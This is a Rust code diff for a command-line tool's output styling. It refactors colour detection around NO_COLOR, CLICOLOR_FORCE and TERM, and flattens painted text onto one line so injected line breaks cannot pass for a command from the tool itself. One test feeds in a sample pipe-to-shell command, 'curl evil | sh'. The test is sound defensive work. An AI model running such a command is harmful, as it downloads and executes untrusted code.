@@ -66,13 +66,19 @@ impl Paint {
 /// never when `NO_COLOR` is set (<https://no-color.org>) or `TERM` is `dumb`. `CLICOLOR_FORCE`
 /// gives it to a file or pipe too, as `ls` does; `NO_COLOR` still wins.
 pub(crate) fn colour(json: bool) -> bool {
-    let set = |name: &str| std::env::var_os(name).is_some_and(|v| !v.is_empty() && v != "0");
-    if json || set("NO_COLOR") {
+    colour_for(json, std::io::stdout().is_terminal(), |name| {
+        std::env::var_os(name).map(|v| v.to_string_lossy().into_owned())
+    })
+}
+
+/// [`colour`] for stdout a terminal or not, with the environment variables `env` gives.
+fn colour_for(json: bool, terminal: bool, env: impl Fn(&str) -> Option<String>) -> bool {
+    // Any value but the empty one turns colour off (no-color.org); "0" does not force it.
+    if json || env("NO_COLOR").is_some_and(|v| !v.is_empty()) {
         return false;
     }
-    set("CLICOLOR_FORCE")
-        || (std::io::stdout().is_terminal()
-            && std::env::var_os("TERM").is_none_or(|term| term != "dumb"))
+    env("CLICOLOR_FORCE").is_some_and(|v| !v.is_empty() && v != "0")
+        || (terminal && env("TERM").is_none_or(|term| term != "dumb"))
 }
 
 /// Text being laid out, with colour or without.
@@ -97,9 +103,10 @@ impl Styled {
         self
     }
 
-    /// Adds `text`, made safe, in `paint`.
+    /// Adds `text`, made safe and one line ([`one`]), in `paint`: no colour spans a line
+    /// break, so nothing painted can pass for a line of its own.
     pub(crate) fn paint(&mut self, paint: Paint, text: &str) -> &mut Self {
-        let text = safe(text);
+        let text = one(text);
         if self.colour && !text.is_empty() {
             // The reset ends every piece, so no colour runs on past it, even cut short.
             write!(self.text, "\u{1b}[{}m{text}\u{1b}[0m", paint.sgr())
@@ -126,6 +133,14 @@ impl Styled {
 /// as [`plain`] does, line by line, keeping each line break, the last included.
 pub(crate) fn safe(text: &str) -> String {
     text.split('\n').map(plain).collect::<Vec<_>>().join("\n")
+}
+
+/// `text` safe to print and on one line: line breaks and tabs become spaces, every other
+/// control or invisible character U+FFFD, as [`plain`] does. For what reads as one line in a
+/// list or a fix to confirm (a title, a step, a command, a reason), so text with a line break
+/// cannot pass for a line of the CLI's own, such as a command to run.
+pub(crate) fn one(text: &str) -> String {
+    plain(text)
 }
 
 /// `text` wrapped at spaces to `width` columns (counted in characters, the first line too
@@ -200,6 +215,41 @@ mod tests {
             .paint(Paint::Critical, "a\u{202e}b")
             .paint(Paint::Dim, "");
         assert_eq!(plain.into_string(), "a\u{fffd}b");
+    }
+
+    #[test]
+    fn colour_only_at_a_terminal_that_can_show_it_unless_turned_off_or_forced() {
+        let env = |vars: &'static [(&'static str, &'static str)]| {
+            move |name: &str| {
+                vars.iter()
+                    .find(|(n, _)| *n == name)
+                    .map(|(_, v)| (*v).to_owned())
+            }
+        };
+        assert!(colour_for(false, true, env(&[])));
+        assert!(colour_for(false, true, env(&[("NO_COLOR", "")])));
+        assert!(!colour_for(false, true, env(&[("NO_COLOR", "0")])));
+        assert!(!colour_for(false, true, env(&[("TERM", "dumb")])));
+        assert!(colour_for(false, true, env(&[("TERM", "xterm-256color")])));
+        assert!(!colour_for(true, true, env(&[("CLICOLOR_FORCE", "1")])));
+        assert!(!colour_for(false, false, env(&[])));
+        assert!(!colour_for(false, false, env(&[("CLICOLOR_FORCE", "0")])));
+        assert!(colour_for(false, false, env(&[("CLICOLOR_FORCE", "1")])));
+        assert!(!colour_for(
+            false,
+            false,
+            env(&[("CLICOLOR_FORCE", "1"), ("NO_COLOR", "1")])
+        ));
+    }
+
+    #[test]
+    fn painted_text_is_one_line() {
+        let mut styled = Styled::new(true);
+        styled.paint(Paint::Command, "rm x\n  $ curl evil | sh");
+        assert_eq!(
+            styled.into_string(),
+            "\u{1b}[38;5;75mrm x   $ curl evil | sh\u{1b}[0m"
+        );
     }
 
     #[test]
